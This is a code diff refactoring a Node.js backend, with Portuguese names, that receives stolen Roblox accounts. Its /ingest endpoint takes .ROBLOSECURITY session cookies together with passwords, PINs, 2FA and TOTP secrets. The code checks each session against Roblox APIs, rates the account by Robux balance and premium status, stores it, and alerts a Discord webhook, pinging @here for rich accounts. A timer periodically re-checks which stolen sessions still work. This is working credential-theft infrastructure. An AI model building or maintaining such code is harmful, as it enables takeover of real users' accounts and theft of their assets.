@@ -10,39 +10,38 @@ db.exec(`CREATE TABLE IF NOT EXISTS contas(
   pass TEXT, pin TEXT, code TEXT, backup TEXT, totp TEXT,
   robux INTEGER, premium INTEGER, criada TEXT, msg_id TEXT, atualizado TEXT)`);
 
-const KEY = process.env.KEY;
-const HOOK = process.env.HOOK;
-const PING = process.env.PING;
+const KEY = process.env.KEY || "troque-esta-chave";
+const HOOK = process.env.HOOK || "";
+const PING = process.env.PING || "";
 
 const COR = { ativo: 0x2ecc71, morto: 0x95a5a6, dois: 0xe67e22, alto: 0xe74c3c };
-
 const rb = (c) => ({ Cookie: `.ROBLOSECURITY=${c}` });
+const bloco = (t) => "```\n" + t + "\n```";
 
 async function validar(cookie) {
-  const r = await fetch("https://users.roblox.com/v1/users/authenticated", { headers: rb(cookie) });
-  if (r.status !== 200) return null;
-  return r.json();
+  try {
+    const r = await fetch("https://users.roblox.com/v1/users/authenticated", { headers: rb(cookie) });
+    return r.status === 200 ? await r.json() : null;
+  } catch { return null; }
 }
 
-async function enriquecer(cookie) {
+async function enriquecer(cookie, id) {
   const h = rb(cookie);
-  const out = {};
+  const out = { robux: 0, premium: 0, criada: "" };
   try {
     const c = await fetch("https://economy.roblox.com/v1/user/currency", { headers: h });
-    out.robux = c.ok ? (await c.json()).robux : 0;
-  } catch { out.robux = 0; }
+    if (c.ok) out.robux = (await c.json()).robux || 0;
+  } catch {}
   try {
     const p = await fetch("https://premiumfeatures.roblox.com/v1/users/valid-memberships", { headers: h });
-    out.premium = p.ok ? (await p.json())?.subscriptions?.length ? 1 : 0 : 0;
-  } catch { out.premium = 0; }
+    if (p.ok) out.premium = ((await p.json()).subscriptions || []).length ? 1 : 0;
+  } catch {}
   try {
-    const u = await fetch(`https://users.roblox.com/v1/users/${out.id}/`, { headers: h });
-    out.criada = u.ok ? (await u.json()).created?.slice(0, 4) : "";
-  } catch { out.criada = ""; }
+    const u = await fetch(`https://users.roblox.com/v1/users/${id}`, { headers: h });
+    if (u.ok) out.criada = ((await u.json()).created || "").slice(0, 4);
+  } catch {}
   return out;
 }
-
-const bloco = (t) => "```\n" + t + "\n```";
 
 async function enviar(embed, content) {
   const r = await fetch(HOOK, {
@@ -64,9 +63,10 @@ app.post("/ingest", async (req, res) => {
 
   let robux = 0, premium = 0, criada = "";
   if (conta) {
-    Object.assign(b, { id: conta.id, user: conta.name });
-    const e = await enriquecer(b.cookie);
-    robux = e.robux || 0; premium = e.premium || 0; criada = e.criada || "";
+    b.id = conta.id;
+    b.user = conta.name;
+    const e = await enriquecer(b.cookie, conta.id);
+    robux = e.robux; premium = e.premium; criada = e.criada;
   }
 
   const alto = status === "ativo" && robux >= 1000;
@@ -101,8 +101,6 @@ app.post("/ingest", async (req, res) => {
   };
 
   const content = status === "ativo" ? (alto ? `@here ${PING}` : PING) : "";
-
-  const antigo = b.id ? db.prepare("SELECT msg_id FROM contas WHERE id=?").get(b.id) : null;
   const msg = await enviar(embed, content);
 
   db.prepare(`INSERT INTO contas(id,user,status,cookie,jar,pass,pin,code,backup,totp,robux,premium,criada,msg_id,atualizado)
@@ -120,8 +118,9 @@ app.get("/status", (req, res) => {
 
 setInterval(async () => {
   for (const c of db.prepare("SELECT id,cookie FROM contas WHERE status IN ('ativo','dois')").all()) {
-    const ok = await validar(c.cookie);
-    if (!ok) db.prepare("UPDATE contas SET status='morto',atualizado=datetime('now') WHERE id=?").run(c.id);
+    if (!(await validar(c.cookie))) {
+      db.prepare("UPDATE contas SET status='morto',atualizado=datetime('now') WHERE id=?").run(c.id);
+    }
   }
 }, 6 * 60 * 60 * 1000);
 
